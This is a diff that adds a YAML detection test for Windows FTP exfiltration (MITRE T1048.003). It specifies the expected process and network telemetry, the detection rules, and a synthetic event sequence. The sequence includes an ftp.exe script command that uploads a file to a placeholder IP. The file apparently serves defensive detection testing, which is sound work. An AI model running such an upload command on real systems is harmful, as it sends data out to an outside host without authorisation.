@@ -1,0 +1,39 @@
+id: win-exfil-ftp
+name: Upload over FTP
+description: Sends a file with the built-in FTP client and a script file.
+technique: T1048.003
+related_techniques: [T1059, T1202]
+platform: windows
+references: ["https://attack.mitre.org/techniques/T1048/003/"]
+expected_telemetry:
+  - id: ftp-start
+    description: ftp.exe called with a script
+    category: process_creation
+    match:
+      program:
+        OriginalFileName: ftp.exe
+      arguments:
+        CommandLine|contains|windash: ' -s:'
+  - id: ftp-connection
+    description: Outgoing connection to port 21
+    category: network_connection
+    match:
+      connection:
+        DestinationPort: 21
+expected_detections:
+  - id: ftp-upload
+    description: An alert for the scripted FTP transfer
+    techniques: [T1048.003]
+    severity: medium
+synthetic:
+  steps:
+    - event: process
+      ref: ftp
+      image: C:\Windows\System32\ftp.exe
+      original_file_name: ftp.exe
+      command_line: ftp.exe -s:C:\Users\Public\upload.txt 192.0.2.45
+      renamable: true
+    - event: network
+      process: ftp
+      offset: 0.4
+      data: {DestinationIp: 192.0.2.45, DestinationPort: 21}
